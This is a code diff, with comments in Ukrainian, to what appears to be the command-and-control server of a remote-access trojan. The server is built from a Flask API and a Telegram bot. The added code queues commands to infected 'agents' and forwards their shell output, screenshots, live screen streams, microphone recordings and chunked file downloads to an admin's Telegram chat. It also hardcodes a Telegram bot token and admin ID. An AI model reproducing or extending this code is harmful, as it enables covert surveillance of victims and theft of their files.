@@ -1,18 +1,20 @@
-import os, time, uuid, json, threading
+import os, time, uuid, json, threading, base64, io
 from flask import Flask, request, jsonify
 import telebot
 from telebot import types
 
 app = Flask(__name__)
-
 TOKEN = "super-secret-123"
+
 AGENTS = {}
 STREAMS = {}
 LOCK = threading.Lock()
 
 BOT_TOKEN = "9035076175:AAELewbggE44sq9-YSlWSkxMU3GQcX4OM9o"
-ADMIN_ID = 1808166954
+ADMIN_ID = 1808166954 
 bot = telebot.TeleBot(BOT_TOKEN)
+
+DL_STATE = {}
 
 def is_admin(msg):
     return msg.from_user.id == ADMIN_ID
@@ -20,6 +22,7 @@ def is_admin(msg):
 def auth(req):
     return req.headers.get("X-Token") == TOKEN or req.args.get("token") == TOKEN
 
+# --- FLASK API ДЛЯ АГЕНТІВ ---
 @app.route("/api/register", methods=["POST"])
 def register():
     if not auth(request): return "", 401
@@ -93,9 +96,9 @@ def get_stream(aid):
         return jsonify({"img": STREAMS.get(aid, {}).get(stype)})
 
 @app.route("/")
-def index():
-    return "Panel is running!"
+def index(): return "Panel is running!"
 
+# --- ЛОГІКА БОТА ---
 @bot.message_handler(commands=['start'])
 def start(message):
     if not is_admin(message): return
@@ -151,6 +154,8 @@ def action_handler(call):
         with LOCK:
             if aid in AGENTS: AGENTS[aid]["queue"].append(cmd)
         bot.answer_callback_query(call.id, "Команду відправлено.")
+        if action == "scr":
+            threading.Thread(target=send_stream, args=(aid,), daemon=True).start()
     except Exception as e:
         bot.answer_callback_query(call.id, f"Помилка: {e}")
 
@@ -164,10 +169,69 @@ def send_shell(message, aid):
     except Exception as e:
         bot.send_message(message.chat.id, f"Помилка: {e}")
 
-def run_bot():
-    bot.polling(none_stop=True)
+# --- ФОНОВІ ПОТОКИ ---
+def result_poller():
+    while True:
+        with LOCK:
+            agents = list(AGENTS.keys())
+        for aid in agents:
+            with LOCK:
+                a = AGENTS.get(aid)
+                if not a: continue
+                res = a["results"][:]
+                a["results"].clear()
+            
+            for entry in res:
+                for item in entry.get("data", []):
+                    data = item.get("res", {})
+                    cmd = item.get("cmd", "")
+                    
+                    if "out" in data:
+                        bot.send_message(ADMIN_ID, f"`{cmd}`\n{data['out']}", parse_mode="Markdown")
+                    elif "img" in data:
+                        try: bot.send_photo(ADMIN_ID, base64.b64decode(data["img"]))
+                        except: pass
+                    elif "file" in data:
+                        try: bot.send_document(ADMIN_ID, base64.b64decode(data["file"]), visible_file_name=data.get("name", "file.bin"))
+                        except: pass
+                    elif "audio" in data:
+                        try: bot.send_audio(ADMIN_ID, base64.b64decode(data["audio"]), visible_file_name="mic.wav")
+                        except: pass
+                    elif "saved" in data:
+                        path = data["saved"]
+                        bot.send_message(ADMIN_ID, f"⏳ Збираю та скачую файл: {path}")
+                        with LOCK: AGENTS[aid]["queue"].append(f"dl:{path}")
+                    elif "dl_start" in data:
+                        name = data.get("name", "file.bin")
+                        size = data.get("size", 0)
+                        path = cmd.replace("dl:", "").strip()
+                        DL_STATE[aid] = {"name": name, "size": size, "path": path, "buffer": b"", "offset": 0}
+                        with LOCK: AGENTS[aid]["queue"].append(f"dl_chunk:{path}|0|{min(1024*1024*5, size)}")
+                    elif "chunk" in data:
+                        state = DL_STATE.get(aid)
+                        if state:
+                            chunk = base64.b64decode(data["chunk"])
+                            state["buffer"] += chunk
+                            state["offset"] += len(chunk)
+                            if state["offset"] >= state["size"]:
+                                bot.send_document(ADMIN_ID, state["buffer"], visible_file_name=state["name"])
+                                del DL_STATE[aid]
+                            else:
+                                with LOCK: AGENTS[aid]["queue"].append(f"dl_chunk:{state['path']}|{state['offset']}|{min(1024*1024*5, state['size']-state['offset'])}")
+        time.sleep(2)
 
-threading.Thread(target=run_bot, daemon=True).start()
+def send_stream(aid):
+    with LOCK: AGENTS[aid]["queue"].append("screen_stream:")
+    for _ in range(5): # Шлемо 5 скріншотів поспіль
+        time.sleep(2)
+        with LOCK:
+            b64 = STREAMS.get(aid, {}).get("screen")
+        if b64:
+            try: bot.send_photo(ADMIN_ID, base64.b64decode(b64), disable_notification=True)
+            except: pass
+    with LOCK: AGENTS[aid]["queue"].append("stream_stop:")
+
+threading.Thread(target=result_poller, daemon=True).start()
 
 if __name__ == "__main__":
     app.run(host="0.0.0.0", port=int(os.environ.get("PORT", 5000)))
